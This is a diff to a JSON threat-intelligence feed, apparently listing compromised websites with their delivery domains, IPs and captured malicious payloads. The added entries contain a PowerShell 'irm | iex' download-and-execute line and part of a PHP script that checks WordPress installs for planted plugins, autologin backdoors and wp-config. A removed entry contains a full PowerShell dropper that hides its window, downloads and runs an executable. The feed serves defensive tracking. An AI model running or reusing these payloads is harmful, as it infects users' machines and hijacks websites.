@@ -1,5 +1,40 @@
 [
   {
+    "UrlDomain": "essencials.com.br",
+    "DeliveryUrl": [
+      "likingdropout.site",
+      "5ndz10b6.iyog2022oc.org"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "191.6.223.113"
+    ],
+    "Related": [],
+    "Payload": "$tok='av-DbTVZit0arD1hYKONOJCRMSo1XonOXWxlsaYFC2A';$id='e1c24e7f94a4dea5';$interval=420; function _ea_inv($cfg){ $r=array('ts'=>time(),'wp'=>(function_exists('get_bloginfo')?get_bloginfo('version'):''),'php'=>PHP_VERSION); $chk=function($p,$m){$o=array('path'=>$p,'exists'=>false,'marker'=>false,'size'=>0);if(!$p||!is_string($p))return $o; if(@is_file($p)){$b=@file_get_contents($p);$o['exists']=true;$o['size']=strlen((string)$b);$o['marker']=($b&&strpos($b,$m)!==false);}return $o;}; $r['stub']=$chk($cfg['stub'],$cfg['ctrl']); $vis=array('plugin'=>null,'paths'=>array()); foreach($cfg['vis_paths'] as $_vp){$vis['paths'][]=$chk($_vp,$cfg['vis']);} $found=null;foreach($vis['paths'] as $_p){if(!empty($_p['marker'])){$found=$_p;break;}} if(!$found){$pd=WP_CONTENT_DIR.'/plugins';if(@is_dir($pd)){foreach(@glob($pd.'/*/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_plug')!==false){$found=$chk($_f,'// ea_plug');break;}}} $vis['plugin']=$found?:array('path'=>'','exists'=>false,'marker'=>false); $r['visitor']=$vis; $mu=array('path'=>'','exists'=>false,'marker'=>false);$md=WP_CONTENT_DIR.'/mu-plugins'; if(@is_dir($md)){foreach(@glob($md.'/*.php')?:array() as $_f){$b=@file_get_contents($_f);if($b&&strpos($b,'// ea_mu')!==false){$mu=$chk($_f,'// ea_mu');break;}}} $r['mu_autologin']=$mu; $ft=0;$fw=0;$td=WP_CONTENT_DIR.'/themes';if(@is_dir($td)){foreach(@glob($td.'/*/functions.php')?:array() as $_f){$ft++;$b=@file_get_contents($_f);if($b&&strpos($b,'// _ea_al')!==false)$fw++;}} $r['functions_autologin']=array('themes_total'=>$ft,'themes_with_marker'=>$fw); $wpc=array('path'=>(defined('ABSPATH')?ABSPATH.'wp-config.php':''),'exists'=>false,'marker'=>false); if($wpc['path']&&@is_file($wpc['path'])){$b=@file_get_contents($wpc['path']);$wpc['exists']=true;$wpc['marker']=($b&&(",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx6uj8pb0dgo0omlhyvrxu9n",
+    "ScannedAt": "2026-12-03T00:58:30.300000+00:00"
+  },
+  {
+    "UrlDomain": "theindiawire.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/z56eN_xVVfGrxdn6=35bfd803957cf1df"
+    ],
+    "IP": [
+      "93.127.179.220"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/z56eN_xVVfGrxdn6=35bfd803957cf1df' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/z56eN_xVVfGrxdn6=35bfd803957cf1df"
+    ],
+    "ReportId": "cmx6ue3na0dfo0omlxg47ig2w",
+    "ScannedAt": "2026-12-03T00:54:30.447000+00:00"
+  },
+  {
     "UrlDomain": "frauenchor-gladbach.de",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -9554,34 +9589,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmwyceukd0gn60omlmkcltw7a",
     "ScannedAt": "2026-11-27T02:09:02.857000+00:00"
-  },
-  {
-    "UrlDomain": "wpmagazam.com.tr",
-    "DeliveryUrl": [
-      "browse-login.info",
-      "secuius.com"
-    ],
-    "PayloadUrl": [
-      "https://secuius.com/yIY"
-    ],
-    "IP": [
-      "104.21.69.181"
-    ],
-    "Related": [
-      {
-        "Value": "https://secuius.com/tk.js?ver=1.0.1",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://browse-login.info/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29929017",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "$url = \"https://secuius[.]com/yIY\";\n$filename = \"Franz.exe\";\n$path = \"$env:TEMP\";\n$archive = Join-Path $path \"d19JSWg2.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://secuius.com/yIY"
-    ],
-    "ReportId": "cmwy9vogu0gk80omlqmmdiw5j",
-    "ScannedAt": "2026-11-27T00:58:09.268000+00:00"
   }
 ]
